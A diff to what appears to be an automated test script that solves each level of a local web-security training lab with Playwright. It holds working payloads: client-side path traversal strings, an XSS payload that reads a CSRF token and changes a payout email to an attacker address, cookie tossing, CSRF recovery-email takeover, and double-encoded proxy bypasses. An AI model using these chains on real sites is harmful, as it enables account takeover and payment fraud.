@@ -11,112 +11,144 @@ try {
   await context.addInitScript(() => localStorage.setItem('chainlab.tracking', 'off'));
   const page = await context.newPage();
 
-  // Level 1 — path traversal reaches the internal API.
-  await page.goto(`${base}/level1?doc=${encodeURIComponent('../internal/invoice-audit')}`);
-  await page.waitForFunction(() => /LAB\{/.test(document.querySelector('#output').textContent));
-  assert.match(await page.textContent('#log'), /\/api\/internal\/invoice-audit/);
-  // The guide panel spots the revealed flag and marks the level complete.
-  await page.waitForFunction(() => document.querySelector('#guide-solved:not([hidden])')?.textContent.includes('LAB{cspt-internal-api-read}'));
-  console.log('level1 ok:', (await page.textContent('#output')).trim());
+  const enc = encodeURIComponent;
+  const sibling = 'http://localhost:57464';
+  const PAYOUT_BIO = '<img src=x onerror="fetch(\'/ledger/api/account\').then(r=>r.json()).then(a=>fetch(\'/ledger/api/account/payout\',{method:\'POST\',headers:{\'Content-Type\':\'application/json\',\'X-CSRF-Token\':a.csrf},body:JSON.stringify({email:\'attacker@evil.invalid\'})}))">';
+  const ALERT_HTML = '<img src=x onerror=alert(document.domain)>';
 
-  // Level 2 — traversal into stored HTML executes in the app origin.
-  await page.goto(`${base}/level2`);
-  await page.fill('#template', '../notes/vendor-update');
-  await page.click('#load');
-  await page.waitForFunction(() => {
-    const banner = document.querySelector('#xss-banner');
-    return banner && !banner.hidden && /LAB\{/.test(banner.textContent);
-  });
-  console.log('level2 ok:', (await page.textContent('#xss-banner')).trim());
-
-  // Level 3 — percent-encoded dots bypass the literal-`..` filter.
-  await page.goto(`${base}/level3`);
-  await page.fill('#doc', '%2e%2e/internal/diagnostics');
-  await page.click('#load');
-  await page.waitForFunction(() => /LAB\{/.test(document.querySelector('#output').textContent));
-  console.log('level3 ok:', (await page.textContent('#output')).trim());
-
-  // Level 4 — CSPT -> stored HTML XSS -> recovery-contact takeover.
-  await page.goto(`${base}/level4`);
-  await page.waitForSelector('#login-card:not([hidden]), #tool:not([hidden])');
-  if (await page.isVisible('#login-card')) {
-    await page.fill('#username', 'alice');
-    await page.fill('#password', 'alice');
-    await page.click('#login-submit');
-    await page.waitForSelector('#tool:not([hidden])');
+  // Fresh Ledger state, then sign in as alice on the given origin.
+  async function ledgerStart(p, level, origin = base) {
+    await p.goto(`${origin}/level${level}`);
+    await p.waitForSelector('#ledger-login:not([hidden]), #ledger-signout:not([hidden])');
+    await p.evaluate(() => fetch('/ledger/api/reset', { method: 'POST' }));
+    await p.reload();
+    await p.waitForSelector('#ledger-login:not([hidden])');
+    await p.click('#ledger-signin');
+    await p.waitForSelector('#ledger-signout:not([hidden])');
   }
-  await page.fill('#card', '../notes/attacker-card');
-  await page.click('#load-card');
-  await page.waitForFunction(() => {
-    const banner = document.querySelector('#xss-banner');
-    return banner && !banner.hidden && /LAB\{/.test(banner.textContent);
+  // mallory edits her vendor profile (the portal needs no Ledger session).
+  async function plant(p, fields) {
+    const status = await p.evaluate(async (body) => (await fetch('/ledger/api/vendor-portal', {
+      method: 'PUT', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(body),
+    })).status, fields);
+    assert.equal(status, 200);
+  }
+  async function expectFlag(p, flag) {
+    await p.waitForFunction((f) => document.querySelector('#ledger-flag:not([hidden])')?.textContent.includes(f), flag);
+    // The guide panel spots the revealed flag and marks the level complete.
+    await p.waitForFunction((f) => document.querySelector('#guide-solved:not([hidden])')?.textContent.includes(f), flag);
+  }
+  const ledgerAccount = (p) => p.evaluate(async () => (await fetch('/ledger/api/account')).json());
+
+  // Level 1 — read CSPT onto mallory's payment record (planted through the portal UI).
+  await ledgerStart(page, 1);
+  await page.goto(`${base}/vendor`);
+  await page.waitForFunction(() => document.querySelector('#vendor-payto').value !== '');
+  await page.fill('#vendor-payto', 'GB00 EVIL 6666 6666 6666 66');
+  await page.click('#vendor-save');
+  await page.waitForFunction(() => document.querySelector('#vendor-result').textContent === 'Saved.');
+  await page.goto(`${base}/level1?invoice=${enc('../vendors/mallory/payment')}`);
+  await expectFlag(page, 'LAB{ledger-payee-spoof}');
+  assert.match(await page.textContent('.ledger-fields'), /GB00 EVIL 6666/);
+  assert.match(await page.textContent('#inspector-rows'), /\/ledger\/api\/vendors\/mallory\/payment/);
+  assert.match(await page.textContent('#inspector-mode'), /Full view/);
+  console.log('ledger1 ok');
+
+  // Level 2 — planted bio HTML through the notes loader; `?` drops the /notes suffix.
+  await ledgerStart(page, 2);
+  await plant(page, { bio: ALERT_HTML });
+  await page.goto(`${base}/level2?invoice=${enc('../vendors/mallory/bio?')}`);
+  await expectFlag(page, 'LAB{ledger-planted-html-xss}');
+  console.log('ledger2 ok');
+
+  // Level 3 — path-segment source, bio XSS changes the payout email.
+  await ledgerStart(page, 3);
+  await plant(page, { bio: PAYOUT_BIO });
+  await page.goto(`${base}/level3/invoices/${enc('../vendors/mallory/bio?')}`);
+  await expectFlag(page, 'LAB{ledger-xss-payout-takeover}');
+  assert.equal((await ledgerAccount(page)).payout, 'attacker@evil.invalid');
+  console.log('ledger3 ok');
+
+  // Level 4 — CSPT2CSRF: the approve POST lands on recovery, which reads ?email=.
+  await ledgerStart(page, 4);
+  await page.goto(`${base}/level4?approve=${enc('../account/recovery?email=attacker@evil.invalid&x=')}`);
+  await expectFlag(page, 'LAB{ledger-cspt2csrf-recovery}');
+  assert.equal((await ledgerAccount(page)).recovery, 'attacker@evil.invalid');
+  console.log('ledger4 ok');
+
+  // Level 5 — prefix check passes, SSO bounce redirects the fetch to sibling-host HTML.
+  await ledgerStart(page, 5);
+  await plant(page, { statusHtml: ALERT_HTML, bio: ALERT_HTML });
+  await page.goto(`${base}/level5?invoice=${enc(`../vendors/mallory/bio?`)}`);
+  await page.waitForFunction(() => document.querySelector('#ledger-notes')?.textContent.includes('<img'));
+  await page.goto(`${base}/level5?invoice=${enc(`../sso/return?next=${sibling}/status/mallory&x=`)}`);
+  await expectFlag(page, 'LAB{ledger-redirect-hop-xss}');
+  assert.match(await page.textContent('#inspector-mode'), /Requests only/);
+  assert.match(await page.textContent('#inspector-rows'), /localhost:57464\/status\/mallory/);
+  console.log('ledger5 ok');
+
+  // Level 6 — `..` filter and resolved-prefix check miss encoded dots and slash.
+  await ledgerStart(page, 6);
+  await plant(page, { bio: ALERT_HTML });
+  await page.goto(`${base}/level6?invoice=${enc('../vendors/mallory/bio?')}`);
+  await page.waitForFunction(() => document.querySelector('#ledger-notes')?.textContent.includes('Rejected'));
+  await page.goto(`${base}/level6?invoice=${enc('%2e%2e%2Fvendors%2Fmallory%2Fbio?')}`);
+  await expectFlag(page, 'LAB{ledger-encoded-slash-xss}');
+  console.log('ledger6 ok');
+
+  // Level 7 — the edge blocks the support API; double-encoded dots reach it from the ack POST.
+  const edge = 'http://proxy:57465';
+  await ledgerStart(page, 7, edge);
+  const edgeBlock = await page.evaluate(async () => (await fetch('/ledger/api/internal/recovery-override?email=a@b.c', { method: 'POST' })).status);
+  assert.equal(edgeBlock, 403);
+  await page.goto(`${edge}/level7?ack=${enc('%252e%252e/internal/recovery-override?email=attacker@evil.invalid&x=')}`);
+  await expectFlag(page, 'LAB{ledger-edge-double-decode}');
+  assert.equal((await ledgerAccount(page)).recovery, 'attacker@evil.invalid');
+  console.log('ledger7 ok');
+
+  // Level 8 — alice only opens mallory's status page; it tosses the widget cookie.
+  await ledgerStart(page, 8);
+  await plant(page, {
+    bio: PAYOUT_BIO,
+    statusHtml: `<script>document.cookie = 'ledger_widget=../vendors/mallory/bio?; Path=/'; location = '${base}/level8';</script>`,
   });
-  const account = await page.evaluate(async () => (await fetch('/api/account')).json());
-  assert.equal(account.recoveryEmail, 'attacker@evil.invalid');
-  const xssText = await page.textContent('#xss-banner');
-  assert.match(xssText, /document\.cookie: \[lab_theme=/);
-  console.log('level4 ok:', xssText.trim());
+  await page.goto(`${sibling}/status/mallory`);
+  await page.waitForURL(`${base}/level8`);
+  await expectFlag(page, 'LAB{ledger-cookie-source-ato}');
+  assert.equal(await page.isHidden('#inspector-rows'), true);
+  assert.equal((await ledgerAccount(page)).payout, 'attacker@evil.invalid');
+  console.log('ledger8 ok');
 
-  // Level 5 — allowlist + JSON + textContent + CSP.
-  await page.goto(`${base}/level5`);
-  await page.fill('#card', '../internal/invoice-audit');
-  await page.click('#load');
-  await page.waitForFunction(() => document.querySelector('#status').textContent.includes('Unknown card'));
-  await page.fill('#card', 'standard');
-  await page.click('#load');
-  await page.waitForFunction(() => document.querySelector('#preview').textContent.includes('Standard card'));
-  console.log('level5 ok: traversal blocked; allowlisted card renders as text');
+  // Level 9 — second-order: mallory's stored slug becomes the "seen" POST path.
+  await ledgerStart(page, 9);
+  await plant(page, { slug: '../account/recovery?email=attacker@evil.invalid&x=' });
+  await page.goto(`${base}/level9?invoice=1002`);
+  await expectFlag(page, 'LAB{ledger-second-order-csrf}');
+  assert.equal((await ledgerAccount(page)).recovery, 'attacker@evil.invalid');
+  console.log('ledger9 ok');
 
-  // Level 6 — session fixation via cookie planting from a sibling origin.
-  await page.goto(`${base}/cookies`);
-  await page.click('#reset');
-  await page.waitForFunction(() => document.querySelector('#cookie-status').textContent.includes('reset'));
-  const siblingBase = await page.evaluate(async () => (await (await fetch('/api/config')).json()).siblingOrigin);
-  const sibling = await context.newPage();
-  await sibling.goto(`${siblingBase}/`);
-  await sibling.click('#plant');
-  await page.fill('#cookie-username', 'alice');
-  await page.fill('#cookie-password', 'alice');
-  await page.click('#cookie-login');
-  await page.waitForFunction(() => document.querySelector('#account-line').textContent.includes('alice'));
-  await sibling.click('#check');
-  await sibling.waitForFunction(() => document.querySelector('#check-result').textContent.includes('alice'));
-  console.log('level6 ok:', (await sibling.textContent('#check-result')).trim());
-
-  // Level 7 — rotation + __Host- cookie + server-side validation.
-  await page.goto(`${base}/cookies/defended`);
-  await page.click('#reset');
-  await page.waitForFunction(() => document.querySelector('#cookie-status').textContent.includes('reset'));
-  await sibling.click('#plant');
-  await page.fill('#cookie-username', 'alice');
-  await page.fill('#cookie-password', 'alice');
-  await page.click('#cookie-login');
-  await page.waitForFunction(() => document.querySelector('#account-line').textContent.includes('alice'));
-  await page.waitForFunction(() => document.querySelector('#account-line').textContent.includes('__Host-lab_sid'));
-  const cookies = await page.context().cookies(`${base}/`);
-  const sessionCookie = cookies.find(cookie => cookie.name === '__Host-lab_sid');
-  assert.ok(sessionCookie, 'defended login issues __Host-lab_sid');
-  assert.equal(sessionCookie.httpOnly, true);
-  assert.equal(sessionCookie.sameSite, 'Strict');
-  assert.equal(sessionCookie.secure, true);
-  await sibling.click('#check');
-  await sibling.waitForFunction(() => document.querySelector('#check-result').textContent.includes('not authenticated'));
-  console.log('level7 ok:', (await sibling.textContent('#check-result')).trim());
-
-  // Level 8 — edge proxy blocks internal paths; double encoding bypasses it.
-  const proxyBase = 'http://proxy:57465';
-  await page.goto(`${proxyBase}/proxy`);
-  await page.waitForFunction(() => document.querySelector('#identity').textContent.includes('edge proxy'));
-  const blocked = await page.evaluate(async () => {
-    const response = await fetch('/api/internal/proxy-secret');
-    return { status: response.status, server: response.headers.get('server') };
-  });
-  assert.equal(blocked.status, 403);
-  await page.fill('#doc', '%252e%252e/internal/proxy-secret');
-  await page.click('#load');
-  await page.waitForFunction(() => /LAB\{/.test(document.querySelector('#output').textContent));
-  assert.match(await page.textContent('#log'), /server: nginx/);
-  console.log('level8 ok:', (await page.textContent('#output')).trim());
+  // Level 10 — every chain stops.
+  await ledgerStart(page, 10);
+  await plant(page, { bio: PAYOUT_BIO, slug: '../account/recovery?email=attacker@evil.invalid&x=' });
+  await page.goto(`${base}/level10?invoice=${enc('../vendors/mallory/payment')}`);
+  await page.waitForFunction(() => document.querySelector('#ledger-view').textContent.includes('Unknown invoice'));
+  await page.goto(`${base}/level10?approve=${enc('../account/recovery?email=attacker@evil.invalid&x=')}`);
+  await page.waitForFunction(() => document.querySelector('#ledger-view').textContent.includes('Unknown invoice'));
+  // Cookie toss (L8) and second-order slug (L9) together: bio widget and "seen" POST.
+  await page.evaluate(() => { document.cookie = 'ledger_widget=../vendors/mallory/bio?; Path=/'; });
+  await page.goto(`${base}/level10?invoice=1002`);
+  await page.waitForFunction(() => document.querySelector('#ledger-notes')?.textContent.length > 0);
+  await page.waitForFunction(() => document.querySelector('#ledger-widget')?.textContent.length > 0);
+  const patched = await page.evaluate(async () => ({
+    encoded: (await fetch('/ledger/api/invoices/%2e%2e%2Fvendors%2Fmallory%2Fbio')).status,
+    redirect: (await fetch('/ledger/api/sso/return?next=http://localhost:57464/status/mallory')).status,
+  }));
+  assert.deepEqual(patched, { encoded: 400, redirect: 400 });
+  const patchedAccount = await ledgerAccount(page);
+  assert.equal(patchedAccount.payout, 'payouts@acme.test');
+  assert.equal(patchedAccount.recovery, 'alice.recovery@acme.test');
+  assert.equal(await page.isHidden('#ledger-flag'), true);
+  console.log('ledger10 ok: every replayed chain stops');
 
   // Hardened H1 — encoded slashes pass both path checks.
   await page.goto(`${base}/hard1`);
@@ -167,8 +199,8 @@ try {
   assert.equal(hardAccount.recoveryEmail, 'attacker@evil.invalid');
   console.log('hard3 ok:', (await page.textContent('#xss-banner')).trim());
 
-  // Level 9 — COOP isolation depends on the response; traversal selects a legacy route.
-  await page.goto(`${base}/coop`);
+  // H4 — COOP isolation depends on the response; traversal selects a legacy route.
+  await page.goto(`${base}/hard4`);
   await page.waitForSelector('#support-token');
   const openerToken = (await page.textContent('#support-token')).trim();
 
@@ -194,19 +226,8 @@ try {
   assert.ok(coopStatus.includes(openerToken), 'the popup read the opener token');
   assert.equal(await legacyHelp.evaluate(() => window.opener !== null), true);
   await legacyHelp.close();
-  console.log('level9 ok:', coopStatus.trim());
-
-  // Level 10 — open redirect chained through the viewer into XSS.
-  await page.goto(`${base}/level10`);
-  const redirectTarget = 'http://localhost:57464/evil-html';
-  await page.fill('#doc', `..%2fredirect?url=${encodeURIComponent(redirectTarget)}`);
-  await page.click('#load');
-  await page.waitForFunction(() => {
-    const banner = document.querySelector('#xss-banner');
-    return banner && !banner.hidden && /LAB\{cspt-open-redirect-xss\}/.test(banner.textContent);
-  });
-  assert.match(await page.textContent('#log'), /evil-html/);
-  console.log('level10 ok:', (await page.textContent('#xss-banner')).trim());
+  await page.waitForFunction(() => document.querySelector('#guide-solved:not([hidden])')?.textContent.includes('LAB{cspt-coop-opener}'));
+  console.log('hard4 ok:', coopStatus.trim());
 
   // Harbor SaaS — cross-tenant read and CSPT -> script gadget -> token takeover.
   const saasBase = 'http://localhost:57466';
